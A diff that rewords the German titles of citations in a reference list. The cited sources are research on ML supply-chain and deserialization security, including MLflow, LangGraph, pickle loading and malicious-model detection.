-- [14] [Hydra-Commit zur Blockliste (Warnung vor RCE)](https://github.com/facebookresearch/hydra/commit/4d30546745561adf4e92ad897edb2e340d5685f0)
+- [14] [Hydra-Blocklisten-Commit (Warnung vor RCE)](https://github.com/facebookresearch/hydra/commit/4d30546745561adf4e92ad897edb2e340d5685f0)
 - [15] [Check Point Research – Von SQLi zu RCE: Ausnutzung des Checkpointers von LangGraph](https://research.checkpoint.com/2026/from-sqli-to-rce-exploiting-langgraphs-checkpointer/)
-- [16] [Archive-Slip-Fehler in wertvolle AI/ML-Bounty-Chancen verwandeln](https://blog.huntr.com/pivoting-archive-slip-bugs-into-high-value-ai/ml-bounties)
+- [16] [Archive-Slip-Schwachstellen zu lukrativen KI-/ML-Bounties machen](https://blog.huntr.com/pivoting-archive-slip-bugs-into-high-value-ai/ml-bounties)
 - [17] [Snyk-Sicherheitshinweis und PyFunc-Proof-of-Concept – CVE-2024-37054](https://security.snyk.io/vuln/SNYK-PYTHON-MLFLOW-7210300)
-- [18] [MLflow-Quellcode – PyFunc `model.py`](https://github.com/mlflow/mlflow/blob/master/mlflow/pyfunc/model.py)
-- [19] [MLflow-REST-API – Endpunkte zum Herunterladen und Hochladen von Artefakten](https://mlflow.org/docs/latest/api_reference/rest-api.html)
+- [18] [MLflow-Quelle – PyFunc `model.py`](https://github.com/mlflow/mlflow/blob/master/mlflow/pyfunc/model.py)
+- [19] [MLflow REST-API – Endpunkte zum Herunter- und Hochladen von Artefakten](https://mlflow.org/docs/latest/api_reference/rest-api.html)
 - [20] [0xdf – HTB: SmartHire](https://0xdf.gitlab.io/2026/09/26/htb-smarthire.html)
-- [21] [Binarly MLTracer: Taxonomie zur Umgehung statischer Scanner](https://raw.githubusercontent.com/binarly-io/ai-supply-chain-attacks-research/master/MLTracer/evasion.md)
-- [22] [Binarly – Erkennung schädlicher Modelle mit MLTracer](https://binarly.io/blog/malicious-model-detection-mltracer)
-- [23] [PyTorch-Implementierung von `_load_from_bytes` für Storage](https://raw.githubusercontent.com/pytorch/pytorch/main/torch/storage.py)
-- [24] [CPython-Pickle: Kompatibilitätszuordnung für `find_class`](https://raw.githubusercontent.com/python/cpython/main/Lib/pickle.py)
-- [25] [CPython `_compat_pickle`: Importzuordnung](https://raw.githubusercontent.com/python/cpython/main/Lib/_compat_pickle.py)
+- [21] [Binarly-Taxonomie zur Umgehung statischer MLTracer-Scanner](https://raw.githubusercontent.com/binarly-io/ai-supply-chain-attacks-research/master/MLTracer/evasion.md)
+- [22] [Binarly – Erkennung bösartiger Modelle mit MLTracer](https://binarly.io/blog/malicious-model-detection-mltracer)
+- [23] [PyTorch-Implementierung von Storage `_load_from_bytes`](https://raw.githubusercontent.com/pytorch/pytorch/main/torch/storage.py)
+- [24] [CPython-Pickle-Kompatibilitätszuordnung `find_class`](https://raw.githubusercontent.com/python/cpython/main/Lib/pickle.py)
+- [25] [CPython-Importzuordnung `_compat_pickle`](https://raw.githubusercontent.com/python/cpython/main/Lib/_compat_pickle.py)
